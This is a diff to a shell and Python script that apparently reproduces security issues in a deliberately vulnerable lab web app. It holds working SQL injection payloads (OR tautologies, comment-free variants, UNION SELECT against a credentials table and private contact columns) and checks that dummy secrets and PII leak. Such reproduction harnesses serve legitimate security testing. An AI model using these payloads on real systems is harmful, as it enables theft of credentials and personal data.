@@ -13,20 +13,20 @@ echo "=== [0] Waiting for service readiness (${BASE_URL}/ready) ==="
 ready_ok=0
 for _ in $(seq 1 30); do
   resp="$(curl -fsS -m 2 "${BASE_URL}/ready" 2>/dev/null || true)"
-  if echo "$resp" | python3 -c 'import sys,json; d=json.load(sys.stdin); sys.exit(0 if d.get("service")=="jusnity-delivery-portal-lab" and d.get("contacts_seeded")==6 else 1)' 2>/dev/null; then
+  if echo "$resp" | python3 -c 'import sys,json; d=json.load(sys.stdin); sys.exit(0 if d.get("service")=="jusnity-delivery-portal-lab" else 1)' 2>/dev/null; then
     ready_ok=1
     break
   fi
   sleep 1
 done
 if [[ "$ready_ok" -ne 1 ]]; then
-  echo "ERROR: jusnity-delivery-portal-lab (vulnerable-main) did not become ready on ${BASE_URL}" >&2
+  echo "ERROR: jusnity-delivery-portal-lab did not become ready on ${BASE_URL}" >&2
   exit 1
 fi
 
 pre_logs="$(docker compose exec -T db psql -U postgres -d delivery_portal -t -A -c "SELECT count(*) FROM audit_events;")"
 
-echo "=== [1] Issue 1 (SQL injection in /api/contacts search parameter) ==="
+echo "=== [1] Issue 1 (SQL injection in the tag= search parameter of /api/contacts and /contacts) ==="
 # 正常系：地域タグ east の現役・公開枠だけが返る（基準）
 curl -fsS -m 5 --get "${BASE_URL}/api/contacts" --data-urlencode "tag=east" > "$TMP_DIR/normal.json"
 # 攻撃1：コメントで後続条件を無効化し全件（停止・削除枠含む）を取得
@@ -35,33 +35,59 @@ curl -fsS -m 5 --get "${BASE_URL}/api/contacts" --data-urlencode "tag=' OR '1'='
 curl -fsS -m 5 --get "${BASE_URL}/api/contacts" --data-urlencode "tag=' UNION SELECT cred_name, secret_value, host_ref, 'x' FROM server_credentials -- " > "$TMP_DIR/inj_cred.json"
 # 攻撃3：UNION で非公開の個人情報列を読み出す
 curl -fsS -m 5 --get "${BASE_URL}/api/contacts" --data-urlencode "tag=' UNION SELECT contact_code, full_name, phone, email_addr FROM delivery_contacts -- " > "$TMP_DIR/inj_pii.json"
+# 攻撃4：コメント記号を使わない変種（-- や UNION を弾くだけの対処では防げない）
+curl -fsS -m 5 --get "${BASE_URL}/api/contacts" --data-urlencode "tag=' OR 1=1 OR '1'='1" > "$TMP_DIR/inj_nocomment.json"
+# 攻撃5：コメントも OR も UNION も使わない条件の注入（文字列連結のままだと east の行が返る）
+curl -fsS -m 5 --get "${BASE_URL}/api/contacts" --data-urlencode "tag=east' AND '1'='1" > "$TMP_DIR/inj_bool.json"
+# 攻撃6・7：HTML 版の検索ページ /contacts も同じ連結クエリを使うため、同じ注入が成立する
+curl -fsS -m 5 --get "${BASE_URL}/contacts" --data-urlencode "tag=' UNION SELECT cred_name, secret_value, host_ref, 'x' FROM server_credentials -- " > "$TMP_DIR/page_cred.html"
+curl -fsS -m 5 --get "${BASE_URL}/contacts" --data-urlencode "tag=' OR 1=1 OR '1'='1" > "$TMP_DIR/page_nocomment.html"
 
-python3 - "$TMP_DIR/normal.json" "$TMP_DIR/inj_or.json" "$TMP_DIR/inj_cred.json" "$TMP_DIR/inj_pii.json" <<'PY'
+python3 - "$TMP_DIR" <<'PY'
 import json, pathlib, sys
 
-normal = json.loads(pathlib.Path(sys.argv[1]).read_text(encoding="utf-8"))
-inj_or = json.loads(pathlib.Path(sys.argv[2]).read_text(encoding="utf-8"))
-inj_cred = json.loads(pathlib.Path(sys.argv[3]).read_text(encoding="utf-8"))
-inj_pii = json.loads(pathlib.Path(sys.argv[4]).read_text(encoding="utf-8"))
+tmp = pathlib.Path(sys.argv[1])
 
-normal_codes = [x.get("contact_code") for x in normal.get("items", [])]
+def load(name):
+    return json.loads((tmp / name).read_text(encoding="utf-8"))
+
+def codes_of(obj):
+    return [x.get("contact_code") for x in obj.get("items", [])]
+
+normal_codes = codes_of(load("normal.json"))
 if normal_codes != ["CT-1001", "CT-1002"]:
     sys.exit(f"FAIL: normal east search should return the 2 active public rows, got {normal_codes}")
 
-or_codes = [x.get("contact_code") for x in inj_or.get("items", [])]
+or_codes = codes_of(load("inj_or.json"))
 if not ({"CT-1005", "CT-1006"} <= set(or_codes)):
     sys.exit(f"FAIL: OR-injection did not leak stopped/deleted rows, got {or_codes}")
 
-cred_blob = json.dumps(inj_cred, ensure_ascii=False)
+cred_blob = json.dumps(load("inj_cred.json"), ensure_ascii=False)
 if "DUMMY_LAB_NODE_CONN_SECRET_PRIMARY_DO_NOT_EXPOSE" not in cred_blob:
     sys.exit("FAIL: UNION-injection did not leak server_credentials secret")
 
-pii_blob = json.dumps(inj_pii, ensure_ascii=False)
+pii_blob = json.dumps(load("inj_pii.json"), ensure_ascii=False)
 if "山田 太郎" not in pii_blob or "090-0000-0011" not in pii_blob:
     sys.exit("FAIL: UNION-injection did not leak private name/phone columns")
 
+nocomment_codes = codes_of(load("inj_nocomment.json"))
+if not ({"CT-1005", "CT-1006"} <= set(nocomment_codes)):
+    sys.exit(f"FAIL: comment-free OR-injection did not leak stopped/deleted rows, got {nocomment_codes}")
+
+bool_codes = codes_of(load("inj_bool.json"))
+if bool_codes != ["CT-1001", "CT-1002"]:
+    sys.exit(f"FAIL: comment-free AND-injection was not evaluated as SQL (expected the east rows), got {bool_codes}")
+
+page_cred = (tmp / "page_cred.html").read_text(encoding="utf-8")
+if "DUMMY_LAB_NODE_CONN_SECRET_PRIMARY_DO_NOT_EXPOSE" not in page_cred:
+    sys.exit("FAIL: UNION-injection via /contacts did not leak server_credentials secret")
+
+page_nocomment = (tmp / "page_nocomment.html").read_text(encoding="utf-8")
+if "CT-1005" not in page_nocomment or "CT-1006" not in page_nocomment:
+    sys.exit("FAIL: comment-free OR-injection via /contacts did not leak stopped/deleted rows")
+
 print(f"REPRODUCED Issue 1: SQL injection via tag= leaked stopped/deleted rows ({sorted(set(or_codes))}), "
-      f"server_credentials secrets, and private PII columns.")
+      f"server_credentials secrets, and private PII columns. Comment-free variants and the /contacts page are injectable too.")
 PY
 
 echo "=== [2] Issue 2 (Missing owner authorization on contact detail) ==="
